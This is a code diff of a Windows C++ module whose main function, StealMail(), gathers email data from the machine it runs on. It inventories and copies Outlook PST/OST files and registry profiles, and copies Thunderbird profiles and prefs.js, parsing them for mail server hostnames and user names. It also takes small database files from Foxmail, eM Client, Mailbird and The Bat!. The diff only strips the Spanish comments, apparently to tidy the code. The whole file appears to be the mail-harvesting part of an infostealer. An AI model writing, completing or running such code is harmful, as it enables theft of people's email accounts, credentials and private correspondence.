@@ -1,4 +1,4 @@
-#include "mail.h"
+﻿#include "mail.h"
 #include "../utils/str.h"
 #include <windows.h>
 #include <filesystem>
@@ -107,14 +107,14 @@ static void MAddFile(MCtx& c, const std::string& full, const std::string& rel) {
     MAddBuf(c, rel, (const uint8_t*)b.data(), b.size());
 }
 
-// prefs.js: mail.server.server<N>.hostname + .userName -> "user@host"
+
 static void MParsePrefs(MCtx& c, const std::string& prefsPath) {
     std::ifstream f(prefsPath, std::ios::binary);
     if (!f) return;
     std::string s((std::istreambuf_iterator<char>(f)), std::istreambuf_iterator<char>());
     if (s.empty()) return;
     if (s.size() > 1024 * 1024) s.resize(1024 * 1024);
-    // mapa serverId -> host/user
+
     std::map<std::string, std::string> hosts, users;
     size_t i = 0;
     while (i < s.size()) {
@@ -127,21 +127,21 @@ static void MParsePrefs(MCtx& c, const std::string& prefsPath) {
         if (p == std::string::npos) continue;
         size_t dot = low.find('.', p + strlen(hk) + 1);
         if (dot == std::string::npos) continue;
-        // id entre "server" y siguiente '.'
+
         size_t idStart = p + strlen(hk) + 1;
         std::string id = low.substr(idStart, dot - idStart);
-        // valor entre comillas
+
         size_t q1 = ln.find('"', dot);
         if (q1 == std::string::npos) continue;
         size_t q2 = ln.find('"', q1 + 1);
         if (q2 == std::string::npos || q2 - q1 > 256) continue;
-        // nombre del campo
+
         size_t qp = ln.rfind('"', q1 - 1);
         std::string field;
         if (qp != std::string::npos) {
             size_t qp2 = ln.find('"', qp + 1);
-            // campo es el prefijo: user_pref("mail.server.server2.hostname", ...)
-            // extraemos entre ultimo '.' y '",'
+
+
             size_t ld = ln.rfind('.', q1);
             if (ld != std::string::npos && ld > dot) field = MLower(ln.substr(ld + 1, q1 - ld - 2));
         }
@@ -156,7 +156,7 @@ static void MParsePrefs(MCtx& c, const std::string& prefsPath) {
     }
 }
 
-// Vuelca valores de una clave de registro a texto (para perfiles Outlook)
+
 static void MDumpReg(HKEY root, const wchar_t* sub, std::string& out, int maxSubs) {
     HKEY h = nullptr;
     if (RegOpenKeyExW(root, sub, 0, KEY_READ, &h) != ERROR_SUCCESS) return;
@@ -170,7 +170,7 @@ static void MDumpReg(HKEY root, const wchar_t* sub, std::string& out, int maxSub
         out += "[" + name + "]\n";
         HKEY hs = nullptr;
         if (RegOpenKeyExW(h, sn, 0, KEY_READ, &hs) == ERROR_SUCCESS) {
-            // solo cuenta valores, no vuelca binarios gigantes
+
             DWORD nv = 0;
             if (RegQueryInfoKeyW(hs, nullptr, nullptr, nullptr, nullptr, nullptr, nullptr,
                                  &nv, nullptr, nullptr, nullptr, nullptr) == ERROR_SUCCESS)
@@ -191,7 +191,7 @@ MailOut StealMail() {
         std::string local = MEnv(L"LOCALAPPDATA");
         std::string home = MEnv(L"USERPROFILE");
 
-        // ---- Outlook: inventario PST/OST + perfiles de registro ----
+
         {
             std::string inv;
             if (!local.empty()) {
@@ -211,7 +211,7 @@ MailOut StealMail() {
                         auto sz = fs::file_size(e.path(), ec3);
                         uint64_t kb = ec3 ? 0 : (uint64_t)sz / 1024;
                         inv += fn + " (" + std::to_string(kb) + " KB)\n";
-                        // copia solo ficheros pequenos (xml/srs/dat); pst/ost solo si <=8MB
+
                         bool small = !ec3 && sz > 0 && sz <= kMaxFile;
                         bool isCfg = fl.size() >= 4 && (fl.compare(fl.size()-4,4,".xml")==0 ||
                                      fl.compare(fl.size()-4,4,".srs")==0 || fl.compare(fl.size()-4,4,".dat")==0);
@@ -237,7 +237,7 @@ MailOut StealMail() {
             }
         }
 
-        // ---- Thunderbird ----
+
         if (!appdata.empty()) {
             std::string tb = appdata + "\\Thunderbird";
             MAddFile(c, tb + "\\profiles.ini", "Mail/Thunderbird/profiles.ini");
@@ -260,7 +260,7 @@ MailOut StealMail() {
                     MAddFile(c, base + "\\prefs.js", "Mail/Thunderbird/" + MSafe(dn) + "_prefs.js");
                     std::string prefs = base + "\\prefs.js";
                     if (MHasFile(prefs)) MParsePrefs(c, prefs);
-                    // inventario ImapMail/Mail (nombres de carpetas = cuentas)
+
                     for (const char* sub : {"ImapMail", "Mail"}) {
                         std::string sd = base + "\\" + sub;
                         if (!MIsDir(sd)) continue;
@@ -284,7 +284,7 @@ MailOut StealMail() {
             }
         }
 
-        // ---- Foxmail / eM Client / Mailbird / TheBat (best effort, solo pequenos) ----
+
         if (!appdata.empty()) {
             auto smallDir = [&](const std::string& dir, const std::string& zip, const char** exts, int ne) {
                 if (!MIsDir(dir)) return;
@@ -315,7 +315,7 @@ MailOut StealMail() {
             smallDir(appdata + "\\Mailbird", "Mail/Mailbird", kDb, 7);
             smallDir(appdata + "\\The Bat!", "Mail/TheBat", kDb, 7);
         }
-        // Windows Mail (UWP) -> solo inventario de paquetes
+
         if (!local.empty()) {
             std::string pkgs = local + "\\Packages";
             if (MIsDir(pkgs)) {
